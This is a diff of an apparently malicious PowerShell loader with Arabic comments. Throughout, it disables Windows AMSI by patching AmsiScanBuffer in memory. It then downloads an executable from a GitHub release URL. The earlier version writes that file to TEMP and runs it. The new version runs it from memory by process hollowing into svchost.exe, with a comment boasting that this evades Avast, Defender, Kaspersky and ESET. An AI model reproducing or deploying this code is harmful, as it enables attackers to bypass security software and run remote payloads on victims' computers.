@@ -1,12 +1,94 @@
-$K=Add-Type -MemberDefinition '[DllImport("kernel32")]public static extern IntPtr GetProcAddress(IntPtr h,string n);[DllImport("kernel32")]public static extern IntPtr LoadLibrary(string n);[DllImport("kernel32")]public static extern bool VirtualProtect(IntPtr a,UIntPtr s,uint p,out uint o);' -Name K32 -Namespace '' -PassThru
-$a=$K::LoadLibrary('amsi.dll')
-$s=$K::GetProcAddress($a,'AmsiScanBuffer')
-$p=[byte[]](0x31,0xC0,0xC3)
-$o=0
+$ProgressPreference = 'SilentlyContinue'
+
+# 1. تعطيل AMSI في الذاكرة أولاً
+$K = Add-Type -MemberDefinition '[DllImport("kernel32")]public static extern IntPtr GetProcAddress(IntPtr h,string n);[DllImport("kernel32")]public static extern IntPtr LoadLibrary(string n);[DllImport("kernel32")]public static extern bool VirtualProtect(IntPtr a,UIntPtr s,uint p,out uint o);' -Name K32 -Namespace '' -PassThru
+$a = $K::LoadLibrary('amsi.dll')
+$s = $K::GetProcAddress($a,'AmsiScanBuffer')
+$p = [byte[]](0x31,0xC0,0xC3)
+$o = 0
 [void]$K::VirtualProtect($s,[UIntPtr]3,0x40,[ref]$o)
 [Runtime.InteropServices.Marshal]::Copy($p,0,$s,3)
 [void]$K::VirtualProtect($s,[UIntPtr]3,$o,[ref]$o)
-$ProgressPreference='SilentlyContinue'
-$f="$env:TEMP\c.exe"
-irm "https://github.com/7iek/c/releases/download/x/c.exe" -OutFile $f
-Start-Process $f
+
+# 2. تحميل الأداة المساعدة للـ Process Hollowing (في الذاكرة)
+$hollowCode = @"
+using System;
+using System.Runtime.InteropServices;
+
+public class Hollow {
+    [DllImport("kernel32.dll", SetLastError=true)]
+    public static extern bool CreateProcess(string lpApplicationName, string lpCommandLine, IntPtr lpProcessAttributes, IntPtr lpThreadAttributes, bool bInheritHandles, uint dwCreationFlags, IntPtr lpEnvironment, string lpCurrentDirectory, [In] ref STARTUPINFO lpStartupInfo, out PROCESS_INFORMATION lpProcessInformation);
+
+    [DllImport("ntdll.dll", SetLastError=true)]
+    public static extern uint NtUnmapViewOfSection(IntPtr hProc, IntPtr baseAddr);
+
+    [DllImport("kernel32.dll", SetLastError=true)]
+    public static extern IntPtr VirtualAllocEx(IntPtr hProc, IntPtr lpAddress, uint dwSize, uint flAllocationType, uint flProtect);
+
+    [DllImport("kernel32.dll", SetLastError=true)]
+    public static extern bool WriteProcessMemory(IntPtr hProc, IntPtr lpBaseAddress, byte[] lpBuffer, uint nSize, out IntPtr lpNumberOfBytesWritten);
+
+    [DllImport("kernel32.dll", SetLastError=true)]
+    public static extern bool GetThreadContext(IntPtr hThread, ref CONTEXT lpContext);
+
+    [DllImport("kernel32.dll", SetLastError=true)]
+    public static extern bool SetThreadContext(IntPtr hThread, ref CONTEXT lpContext);
+
+    [DllImport("kernel32.dll", SetLastError=true)]
+    public static extern uint ResumeThread(IntPtr hThread);
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct STARTUPINFO { public uint cb; public string lpReserved; public string lpDesktop; public string lpTitle; public uint dwX; public uint dwY; public uint dwXSize; public uint dwYSize; public uint dwXCountChars; public uint dwYCountChars; public uint dwFillAttribute; public uint dwFlags; public ushort wShowWindow; public ushort cbReserved2; public IntPtr lpReserved2; public IntPtr hStdInput; public IntPtr hStdOutput; public IntPtr hStdError; }
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct PROCESS_INFORMATION { public IntPtr hProcess; public IntPtr hThread; public uint dwProcessId; public uint dwThreadId; }
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct CONTEXT {
+        public uint ContextFlags;
+        public uint Dr0, Dr1, Dr2, Dr3, Dr6, Dr7;
+        public FLOATING_SAVE_AREA FloatSave;
+        public uint SegGs, SegFs, SegEs, SegDs, Edi, Esi, Ebx, Edx, Ecx, Eax, Ebp, Eip, SegCs, EFlags, Esp, SegSs;
+        public byte[] ExtendedRegisters;
+    }
+
+    [StructLayout(LayoutKind.Sequential)]
+    public struct FLOATING_SAVE_AREA { public uint ControlWord; public uint StatusWord; public uint TagWord; public uint ErrorOffset; public uint ErrorSelector; public uint DataOffset; public uint DataSelector; public byte[] RegisterArea; public uint Cr0NpxState; }
+
+    public static bool Run(string targetProc, byte[] payload) {
+        STARTUPINFO si = new STARTUPINFO();
+        si.cb = (uint)Marshal.SizeOf(si);
+        PROCESS_INFORMATION pi = new PROCESS_INFORMATION();
+        if (!CreateProcess(null, targetProc, IntPtr.Zero, IntPtr.Zero, false, 0x4, IntPtr.Zero, null, ref si, out pi)) return false;
+
+        IntPtr baseAddr = (IntPtr)BitConverter.ToInt32(payload, 0xA4);
+        NtUnmapViewOfSection(pi.hProcess, baseAddr);
+
+        int e_lfanew = BitConverter.ToInt32(payload, 0x3C);
+        int sizeOfImage = BitConverter.ToInt32(payload, e_lfanew + 0x50);
+        IntPtr alloc = VirtualAllocEx(pi.hProcess, baseAddr, (uint)sizeOfImage, 0x3000, 0x40);
+        if (alloc == IntPtr.Zero) return false;
+
+        IntPtr bytesWritten;
+        WriteProcessMemory(pi.hProcess, alloc, payload, (uint)payload.Length, out bytesWritten);
+
+        CONTEXT ctx = new CONTEXT();
+        ctx.ContextFlags = 0x10001;
+        GetThreadContext(pi.hThread, ref ctx);
+        ctx.Eax = (uint)alloc.ToInt32() + BitConverter.ToInt32(payload, e_lfanew + 0x28);
+        SetThreadContext(pi.hThread, ref ctx);
+        ResumeThread(pi.hThread);
+        return true;
+    }
+}
+"@
+Add-Type -TypeDefinition $hollowCode -Language CSharp
+
+# 3. سحب الـ Payload كـ Bytes في الذاكرة (بدون حفظ في القرص)
+$url = "https://github.com/7iek/c/releases/download/x/c.exe"
+$wc = New-Object System.Net.WebClient
+$bytes = $wc.DownloadData($url)
+
+# 4. تنفيذ الـ Payload بالغصب داخل عملية شرعية (svchost.exe)
+# هذا يتخطى Avast, Defender, Kaspersky, ESET, واي حماية تشوف القرص
+[void][Hollow]::Run("C:\Windows\System32\svchost.exe", $bytes)
